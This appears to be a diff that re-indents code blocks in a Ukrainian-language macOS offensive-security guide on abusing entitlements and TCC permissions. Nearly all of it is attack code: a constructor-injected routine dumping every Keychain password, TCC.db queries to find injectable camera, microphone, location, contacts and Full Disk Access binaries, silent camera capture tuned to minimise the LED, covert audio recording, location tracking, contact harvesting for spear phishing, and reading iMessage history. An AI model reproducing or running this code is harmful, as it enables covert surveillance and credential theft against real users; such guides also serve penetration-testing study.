@@ -28,10 +28,10 @@ macOS Keychain зберігає:
 ```xml
 <key>keychain-access-groups</key>
 <array>
-<string>com.apple.cfnetwork</string>   <!-- Network passwords -->
-<string>com.apple.security.personal-information.identity</string>  <!-- Personal certs -->
-<string>apple</string>                  <!-- Broad Apple group -->
-<string>InternetAccounts</string>       <!-- Internet account passwords -->
+    <string>com.apple.cfnetwork</string>   <!-- Network passwords -->
+    <string>com.apple.security.personal-information.identity</string>  <!-- Personal certs -->
+    <string>apple</string>                  <!-- Broad Apple group -->
+    <string>InternetAccounts</string>       <!-- Internet account passwords -->
 </array>
 ```
 ### Експлуатація
@@ -40,7 +40,7 @@ macOS Keychain зберігає:
 sqlite3 /tmp/executables.db "
 SELECT path FROM executables
 WHERE entitlementsString LIKE '%keychain-access-groups%'
-AND isAppleBin = 0
+  AND isAppleBin = 0
 ORDER BY privileged DESC;"
 
 # If you can inject into such a binary, enumerate keychain items:
@@ -57,26 +57,26 @@ security find-internet-password -s "github.com" 2>&1
 
 __attribute__((constructor))
 void dumpKeychain(void) {
-NSDictionary *query = @{
-(__bridge id)kSecClass: (__bridge id)kSecClassGenericPassword,
-(__bridge id)kSecReturnAttributes: @YES,
-(__bridge id)kSecReturnData: @YES,
-(__bridge id)kSecMatchLimit: (__bridge id)kSecMatchLimitAll
-};
-
-CFArrayRef results = NULL;
-OSStatus status = SecItemCopyMatching((__bridge CFDictionaryRef)query, (CFTypeRef *)&results);
-
-if (status == errSecSuccess) {
-NSArray *items = (__bridge NSArray *)results;
-for (NSDictionary *item in items) {
-NSString *service = item[(__bridge id)kSecAttrService];
-NSString *account = item[(__bridge id)kSecAttrAccount];
-NSData *passData = item[(__bridge id)kSecValueData];
-NSString *password = [[NSString alloc] initWithData:passData encoding:NSUTF8StringEncoding];
-// service, account, password — the full credential triple
-}
-}
+    NSDictionary *query = @{
+        (__bridge id)kSecClass: (__bridge id)kSecClassGenericPassword,
+        (__bridge id)kSecReturnAttributes: @YES,
+        (__bridge id)kSecReturnData: @YES,
+        (__bridge id)kSecMatchLimit: (__bridge id)kSecMatchLimitAll
+    };
+    
+    CFArrayRef results = NULL;
+    OSStatus status = SecItemCopyMatching((__bridge CFDictionaryRef)query, (CFTypeRef *)&results);
+    
+    if (status == errSecSuccess) {
+        NSArray *items = (__bridge NSArray *)results;
+        for (NSDictionary *item in items) {
+            NSString *service = item[(__bridge id)kSecAttrService];
+            NSString *account = item[(__bridge id)kSecAttrAccount];
+            NSData *passData = item[(__bridge id)kSecValueData];
+            NSString *password = [[NSString alloc] initWithData:passData encoding:NSUTF8StringEncoding];
+            // service, account, password — the full credential triple
+        }
+    }
 }
 ```
 ---
@@ -89,7 +89,7 @@ NSString *password = [[NSString alloc] initWithData:passData encoding:NSUTF8Stri
 ```bash
 # Find camera-authorized binaries
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client FROM access WHERE service='kTCCServiceCamera' AND auth_value=2;"
+  "SELECT client FROM access WHERE service='kTCCServiceCamera' AND auth_value=2;"
 ```
 ### Silent Capture
 ```objc
@@ -102,25 +102,25 @@ sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
 
 @implementation SilentCapture
 - (void)startCapture {
-self.session = [[AVCaptureSession alloc] init];
-AVCaptureDevice *camera = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
-AVCaptureDeviceInput *input = [AVCaptureDeviceInput deviceInputWithDevice:camera error:nil];
-[self.session addInput:input];
-
-AVCaptureVideoDataOutput *output = [[AVCaptureVideoDataOutput alloc] init];
-[output setSampleBufferDelegate:self queue:dispatch_get_global_queue(0, 0)];
-[self.session addOutput:output];
-
-[self.session startRunning];
-// Camera LED turns on — but a brief capture may go unnoticed
+    self.session = [[AVCaptureSession alloc] init];
+    AVCaptureDevice *camera = [AVCaptureDevice defaultDeviceWithMediaType:AVMediaTypeVideo];
+    AVCaptureDeviceInput *input = [AVCaptureDeviceInput deviceInputWithDevice:camera error:nil];
+    [self.session addInput:input];
+    
+    AVCaptureVideoDataOutput *output = [[AVCaptureVideoDataOutput alloc] init];
+    [output setSampleBufferDelegate:self queue:dispatch_get_global_queue(0, 0)];
+    [self.session addOutput:output];
+    
+    [self.session startRunning];
+    // Camera LED turns on — but a brief capture may go unnoticed
 }
 
 - (void)captureOutput:(AVCaptureOutput *)output
-didOutputSampleBuffer:(CMSampleBufferRef)sampleBuffer
-fromConnection:(AVCaptureConnection *)connection {
-// Each frame can be saved to disk or exfiltrated
-// Stop after capturing a few frames to minimize LED time
-[self.session stopRunning];
+    didOutputSampleBuffer:(CMSampleBufferRef)sampleBuffer
+    fromConnection:(AVCaptureConnection *)connection {
+    // Each frame can be saved to disk or exfiltrated
+    // Stop after capturing a few frames to minimize LED time
+    [self.session stopRunning];
 }
 @end
 ```
@@ -137,7 +137,7 @@ fromConnection:(AVCaptureConnection *)connection {
 ```bash
 # Find mic-authorized binaries
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client FROM access WHERE service='kTCCServiceMicrophone' AND auth_value=2;"
+  "SELECT client FROM access WHERE service='kTCCServiceMicrophone' AND auth_value=2;"
 ```
 ### Атака: Ambient Recording
 ```objc
@@ -145,22 +145,22 @@ sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
 #import <AVFoundation/AVFoundation.h>
 
 - (void)recordAudio {
-NSURL *url = [NSURL fileURLWithPath:@"/tmp/recording.m4a"];
-NSDictionary *settings = @{
-AVFormatIDKey: @(kAudioFormatMPEG4AAC),
-AVSampleRateKey: @44100.0,
-AVNumberOfChannelsKey: @1
-};
-AVAudioRecorder *recorder = [[AVAudioRecorder alloc] initWithURL:url settings:settings error:nil];
-[recorder record];
-// Records everything: conversations, phone calls, ambient audio
-
-// Stop after a duration
-dispatch_after(dispatch_time(DISPATCH_TIME_NOW, 60 * NSEC_PER_SEC),
-dispatch_get_main_queue(), ^{
-[recorder stop];
-// Exfiltrate /tmp/recording.m4a
-});
+    NSURL *url = [NSURL fileURLWithPath:@"/tmp/recording.m4a"];
+    NSDictionary *settings = @{
+        AVFormatIDKey: @(kAudioFormatMPEG4AAC),
+        AVSampleRateKey: @44100.0,
+        AVNumberOfChannelsKey: @1
+    };
+    AVAudioRecorder *recorder = [[AVAudioRecorder alloc] initWithURL:url settings:settings error:nil];
+    [recorder record];
+    // Records everything: conversations, phone calls, ambient audio
+    
+    // Stop after a duration
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, 60 * NSEC_PER_SEC),
+                   dispatch_get_main_queue(), ^{
+        [recorder stop];
+        // Exfiltrate /tmp/recording.m4a
+    });
 }
 ```
 ---
@@ -171,7 +171,7 @@ dispatch_get_main_queue(), ^{
 ```bash
 # Find location-authorized binaries
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client FROM access WHERE service LIKE '%Location%' AND auth_value=2;"
+  "SELECT client FROM access WHERE service LIKE '%Location%' AND auth_value=2;"
 ```
 ### Безперервне відстеження
 ```objc
@@ -182,20 +182,20 @@ sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
 
 @implementation Tracker
 - (void)startTracking {
-CLLocationManager *mgr = [[CLLocationManager alloc] init];
-mgr.delegate = self;
-mgr.desiredAccuracy = kCLLocationAccuracyBest;
-[mgr startUpdatingLocation];
+    CLLocationManager *mgr = [[CLLocationManager alloc] init];
+    mgr.delegate = self;
+    mgr.desiredAccuracy = kCLLocationAccuracyBest;
+    [mgr startUpdatingLocation];
 }
 
 - (void)locationManager:(CLLocationManager *)manager
-didUpdateLocations:(NSArray<CLLocation *> *)locations {
-CLLocation *loc = locations.lastObject;
-// loc.coordinate.latitude, loc.coordinate.longitude
-// Reveals: home address, work address, travel patterns, daily routine
-NSString *entry = [NSString stringWithFormat:@"%f,%f,%@\n",
-loc.coordinate.latitude, loc.coordinate.longitude, [NSDate date]];
-// Append to tracking log
+     didUpdateLocations:(NSArray<CLLocation *> *)locations {
+    CLLocation *loc = locations.lastObject;
+    // loc.coordinate.latitude, loc.coordinate.longitude
+    // Reveals: home address, work address, travel patterns, daily routine
+    NSString *entry = [NSString stringWithFormat:@"%f,%f,%@\n",
+        loc.coordinate.latitude, loc.coordinate.longitude, [NSDate date]];
+    // Append to tracking log
 }
 @end
 ```
@@ -213,9 +213,9 @@ loc.coordinate.latitude, loc.coordinate.longitude, [NSDate date]];
 ```bash
 # Find authorized binaries for each service
 for svc in kTCCServiceAddressBook kTCCServiceCalendar kTCCServicePhotos; do
-echo "=== $svc ==="
-sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client FROM access WHERE service='$svc' AND auth_value=2;"
+  echo "=== $svc ==="
+  sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
+    "SELECT client FROM access WHERE service='$svc' AND auth_value=2;"
 done
 ```
 ### Збір контактів
@@ -224,14 +224,14 @@ done
 
 CNContactStore *store = [[CNContactStore alloc] init];
 NSArray *keys = @[CNContactGivenNameKey, CNContactFamilyNameKey,
-CNContactEmailAddressesKey, CNContactPhoneNumbersKey];
+                  CNContactEmailAddressesKey, CNContactPhoneNumbersKey];
 CNContactFetchRequest *request = [[CNContactFetchRequest alloc] initWithKeysToFetch:keys];
 
 [store enumerateContactsWithFetchRequest:request error:nil
-usingBlock:^(CNContact *contact, BOOL *stop) {
-// contact.givenName, contact.familyName
-// contact.emailAddresses, contact.phoneNumbers
-// All contacts exfiltrated for social engineering / spear phishing
+    usingBlock:^(CNContact *contact, BOOL *stop) {
+    // contact.givenName, contact.familyName
+    // contact.emailAddresses, contact.phoneNumbers
+    // All contacts exfiltrated for social engineering / spear phishing
 }];
 ```
 ---
@@ -270,7 +270,7 @@ Full Disk Access надає можливість читати **кожен фа�
 ```bash
 # Find FDA-granted binaries
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client FROM access WHERE service='kTCCServiceSystemPolicyAllFiles' AND auth_value=2;"
+  "SELECT client FROM access WHERE service='kTCCServiceSystemPolicyAllFiles' AND auth_value=2;"
 
 # With FDA, read anything:
 cat ~/Library/Messages/chat.db              # iMessage history
@@ -307,8 +307,8 @@ echo -e "\n[*] High-value TCC grants (injectable binaries):"
 sqlite3 /tmp/executables.db "
 SELECT path, tccPermsStr FROM executables
 WHERE (noLibVal = 1 OR allowDyldEnv = 1)
-AND tccPermsStr IS NOT NULL
-AND tccPermsStr != ''
+  AND tccPermsStr IS NOT NULL
+  AND tccPermsStr != ''
 ORDER BY privileged DESC
 LIMIT 30;" 2>/dev/null
 
@@ -316,7 +316,7 @@ echo -e "\n[*] Keychain-entitled injectable binaries:"
 sqlite3 /tmp/executables.db "
 SELECT path FROM executables
 WHERE entitlementsString LIKE '%keychain-access-groups%'
-AND (noLibVal = 1 OR allowDyldEnv = 1);" 2>/dev/null
+  AND (noLibVal = 1 OR allowDyldEnv = 1);" 2>/dev/null
 
 echo -e "\n[*] iCloud-entitled binaries:"
 sqlite3 /tmp/executables.db "
